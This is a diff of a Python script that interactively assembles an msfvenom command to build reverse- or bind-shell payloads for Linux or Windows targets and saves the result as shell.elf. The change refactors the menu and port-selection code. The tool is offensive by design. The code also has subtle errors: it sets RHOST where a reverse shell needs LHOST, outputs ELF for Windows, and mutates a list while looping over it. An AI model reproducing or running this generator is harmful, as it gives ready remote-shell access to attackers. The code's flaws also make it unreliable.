@@ -19,11 +19,7 @@ if not platform.system() == "Linux":
     print(f"{platform.system()} detected, this script only runs on linux, exiting...")
     sys.exit(1)
 
-# Base msfvenom command; payload components are appended by user selections.
-command = "msfvenom -p"
-
-
-def user_choice(options):
+def user_choice(options, prompt):
     """Prompt the user to choose from a list of options and extend the command.
 
     The first selection is appended as the payload name (after `-p`), and later
@@ -31,36 +27,26 @@ def user_choice(options):
     """
     while True:
         # Display a numbered menu of the available options.
-        index = 0
-        for item in options:
-            index += 1
-            print(f"{index}: {item}")
+        if type(options) != range:
+            max_num = len(options)
+            index = 0
+            for item in options:
+                index += 1
+                print(f"{index}: {item}")
+        else:
+            max_num = options.stop
         try:
-            user_input = int(input("Enter your choice: "))
-            # The initial choice completes the `-p <payload>` portion of the command.
-            if command == "msfvenom -p":
-                return f"{command} {options[user_input - 1]}"
+            user_input = int(input(prompt))
+            
+            if user_input <= max_num and user_input > 0:
+                if type(options) == range: return user_input
+                else: return user_input - 1
+            else:
+                raise ValueError("User input out of range")
 
-            # Subsequent choices extend the payload path (e.g. x64/shell_reverse_tcp).
-            return f"{command}/{options[user_input - 1]}"
         except Exception:
             # Keep prompting until the user enters a valid menu number.
-            print(f"Input not ok! Try entering a number from 1-{len(options)}")
-
-
-def select_port():
-    """Prompt for a TCP port number and validate it is in the 1-65535 range."""
-    while True:
-        try:
-            user_input = int(input("Enter your desired port: "))
-            # Valid TCP ports are 1 through 65535.
-            if user_input > 0 and user_input < 65536:
-                return user_input
-            else:
-                raise ValueError("Port out of range")
-        except Exception:
-            print("Input not ok! Please enter a valid port number")
-
+            print(f"Input not ok! Try entering a number from 1-{max_num}")
 
 def get_ip(interface):
     """Return the IPv4 address for a network interface, or None if unavailable.
@@ -85,42 +71,34 @@ def get_ip(interface):
 
 # Step 1: Choose target operating system.
 options = ["linux", "windows"]
-command = user_choice(options)
+choice = user_choice(options, "Enter your choice: ")
+operating_system = options[choice]
 
 # Step 2: Choose target architecture.
 options = ["x64", "x86"]
-command = user_choice(options)
+choice = user_choice(options, "Enter your choice: ")
+architecture = options[choice]
 
 # Step 3: Choose payload type.
 options = ["shell_reverse_tcp", "shell_bind_tcp"]
-command = user_choice(options)
+choice = user_choice(options, "Enter your choice: ")
+payload = options[choice]
 
 # Step 4: Choose the local/remote port used by the payload.
-port = select_port()
+options = range(1,65535)
+port = user_choice(options, "Enter your desired port: ")
 
 # Step 5: List available network interfaces and let the user pick one with an IPv4 address.
-interfaces = os.listdir("/sys/class/net/")
-for index, item in enumerate(interfaces, start=1):
-    print(f"{index}: {item}")
+options = os.listdir("/sys/class/net/")
+for index, item in enumerate(options, start=1):
+    ip = get_ip(item)
+    if not ip:
+        options.remove(item)
+choice = user_choice(options, "Choose your interface: ")
+ip = get_ip(options[choice])
 
-while True:
-    try:
-        user_input = int(input("Enter your choice: "))
-        # Validate the menu selection before attempting to resolve an IP address.
-        if 1 <= user_input <= len(interfaces):
-            chosen_iface = interfaces[user_input - 1]
-            ip = get_ip(chosen_iface)
-            if ip:
-                # Only accept interfaces that have a usable IPv4 address.
-                break
-            print(f"Interface '{chosen_iface}' has no IPv4 address. Please choose another.")
-        else:
-            print(f"Input not ok! Try entering a number from 1-{len(interfaces)}")
-    except ValueError:
-        print(f"Input not ok! Try entering a number from 1-{len(interfaces)}")
-
-# Build the final msfvenom command with the selected host/port and output file.
-command = f"{command} RHOST={ip} LPORT={port} -f elf > shell.elf"
+# Build the final msfvenom with the selected operating system, architecture, payload, host, and port and output file.
+command = f"msfvenom -p {operating_system}/{architecture}/{payload} RHOST={ip} LPORT={port} -f elf > shell.elf"
 
 print("Generating shell...")
 
